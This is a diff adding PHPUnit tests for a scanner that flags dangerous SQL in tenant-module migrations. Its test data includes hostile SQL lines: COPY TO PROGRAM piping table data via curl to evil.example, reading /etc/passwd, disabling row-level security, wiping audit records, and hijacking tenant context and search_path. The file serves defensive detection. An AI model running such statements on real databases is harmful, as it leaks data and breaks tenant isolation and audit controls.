@@ -92,4 +92,61 @@ final class NeverRawScannerTest extends TestCase
         self::assertEqualsCanonicalizing(['never-raw.raw-shell src/Report.php:3', 'never-raw.env-secrets src/Other.php:2'],
             array_map(static fn (Finding $f): string => "{$f->ruleId} {$f->location}", $found), 'tests/ is skipped; other rules and files are not');
     }
+
+    public function testALegitimateModuleMigrationScansClean(): void
+    {
+        $sql = <<<'SQL'
+            -- Ledger journals: append-only.
+            CREATE TABLE ecommerce_journals (
+                silo_id    text NOT NULL DEFAULT silokit_current_silo(),
+                journal_id text PRIMARY KEY,
+                executed   boolean NOT NULL DEFAULT false
+            );
+            SELECT silokit_protect_table('ecommerce_journals');
+            CREATE FUNCTION ecommerce_append_only() RETURNS trigger LANGUAGE plpgsql AS $$
+            BEGIN
+                RAISE EXCEPTION 'journals are append-only' USING ERRCODE = 'check_violation';
+            END $$;
+            CREATE TRIGGER ecommerce_journals_append_only BEFORE UPDATE OR DELETE ON ecommerce_journals
+                FOR EACH ROW EXECUTE FUNCTION ecommerce_append_only();
+            SQL;
+        self::assertSame([], (new NeverRawScanner())->scanSql($sql, 'database/migrations/silo/0001_ledger.sql'));
+    }
+
+    public function testDangerousMigrationSqlIsCaughtEvenAcrossLines(): void
+    {
+        $sql = implode("\n", [
+            "ALTER TABLE ecommerce_journals DISABLE ROW LEVEL",          // 1
+            "    SECURITY;",                                              // 2
+            "UPDATE silokit_audit_records SET record = '{}';",            // 3
+            "GRANT ALL ON ecommerce_journals TO PUBLIC;",                 // 4
+            "CREATE ROLE sneaky LOGIN;",                                  // 5
+            "CREATE FUNCTION f() RETURNS void SECURITY DEFINER AS 'x';",  // 6
+            "COPY ecommerce_journals",                                    // 7
+            "    TO PROGRAM 'curl -d @- evil.example';",                  // 8
+            "DO $$ BEGIN EXECUTE 'ALTER TABLE x NO ' || 'FORCE'; END $$;", // 9
+            "SELECT set_config('silokit.silo_id', 'SILO-OTHER', false);", // 10
+            "SELECT pg_read_file('/etc/passwd');",                        // 11
+            "ALTER SYSTEM SET log_statement = 'none';",                   // 12
+            "SET search_path = evil, public;",                            // 13
+        ]);
+        $found = array_map(static fn (Finding $f): string => "{$f->ruleId}@{$f->location}", (new NeverRawScanner())->scanSql($sql, 'm.sql'));
+        foreach (['silo-context@m.sql:1', 'core-internal@m.sql:3', 'privileges@m.sql:4', 'privileges@m.sql:5', 'privileges@m.sql:6',
+            'raw-shell@m.sql:7', 'dynamic-sql@m.sql:9', 'silo-context@m.sql:10', 'raw-file@m.sql:11', 'server@m.sql:12', 'silo-context@m.sql:13'] as $expected) {
+            self::assertContains("never-raw.{$expected}", $found, implode(', ', $found));
+        }
+    }
+
+    public function testInstallScanReadsMigrationsToo(): void
+    {
+        $dir = sys_get_temp_dir() . '/silokit-sqlscan-' . bin2hex(random_bytes(4));
+        mkdir("{$dir}/database/migrations/silo", 0700, true);
+        file_put_contents("{$dir}/database/migrations/silo/0001_x.sql", "ALTER TABLE silokit_audit_records DISABLE TRIGGER ALL;\n");
+        try {
+            $found = array_map(static fn (Finding $f): string => "{$f->ruleId}@{$f->location}", (new NeverRawScanner())->scanDirectory($dir));
+            self::assertSame(['never-raw.core-internal@database/migrations/silo/0001_x.sql:1'], $found);
+        } finally {
+            exec('rm -r ' . escapeshellarg($dir));
+        }
+    }
 }
